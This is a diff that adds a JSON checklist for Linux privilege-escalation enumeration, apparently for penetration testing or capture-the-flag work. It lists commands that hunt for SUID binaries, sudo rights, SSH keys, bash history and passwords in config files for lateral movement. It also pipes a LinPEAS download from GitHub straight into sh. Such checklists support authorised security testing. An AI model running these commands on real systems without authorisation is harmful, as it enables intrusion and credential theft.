@@ -1,0 +1,24 @@
+{
+  "checklist": [
+    {"step": "User context", "command": "id && whoami && groups", "purpose": "Identify current privileges"},
+    {"step": "System info", "command": "uname -a && cat /etc/os-release", "purpose": "OS and kernel version"},
+    {"step": "Sudo permissions", "command": "sudo -l", "purpose": "Check sudo access — quick win"},
+    {"step": "SUID binaries", "command": "find / -perm -4000 -type f 2>/dev/null", "purpose": "Check GTFOBins for privesc"},
+    {"step": "Capabilities", "command": "getcap -r / 2>/dev/null", "purpose": "Check for capability-based privesc"},
+    {"step": "Cron jobs", "command": "cat /etc/crontab && ls -la /etc/cron.d/ && crontab -l 2>/dev/null", "purpose": "Check for writable cron scripts"},
+    {"step": "Running processes", "command": "ps aux", "purpose": "Services running as root"},
+    {"step": "Network connections", "command": "ss -tlnp", "purpose": "Internal services, pivot targets"},
+    {"step": "Network interfaces", "command": "ip addr && ip route", "purpose": "Multi-homed host = pivot opportunity"},
+    {"step": "Users", "command": "cat /etc/passwd | grep -v nologin | grep -v false", "purpose": "Other user accounts"},
+    {"step": "SSH keys", "command": "find / -name id_rsa -o -name authorized_keys 2>/dev/null", "purpose": "Lateral movement"},
+    {"step": "Bash history", "command": "cat ~/.bash_history 2>/dev/null", "purpose": "Previous commands, passwords, hosts"},
+    {"step": "Config files", "command": "find /var/www /opt /etc -name '*.conf' -o -name '*.cfg' -o -name '*.ini' 2>/dev/null | head -30", "purpose": "Passwords in config files"},
+    {"step": "Docker group", "command": "groups | grep docker", "purpose": "Docker = instant root"},
+    {"step": "Writable PATH", "command": "echo $PATH | tr ':' '\\n' | while read p; do [ -w \"$p\" ] && echo \"WRITABLE: $p\"; done", "purpose": "PATH hijacking"},
+    {"step": "NFS shares", "command": "cat /etc/exports 2>/dev/null", "purpose": "no_root_squash = privesc"}
+  ],
+  "automated_tools": [
+    {"name": "LinPEAS", "command": "curl -L https://github.com/carlospolop/PEASS-ng/releases/latest/download/linpeas.sh | sh"},
+    {"name": "pspy", "description": "Monitor processes without root — good for finding cron jobs"}
+  ]
+}
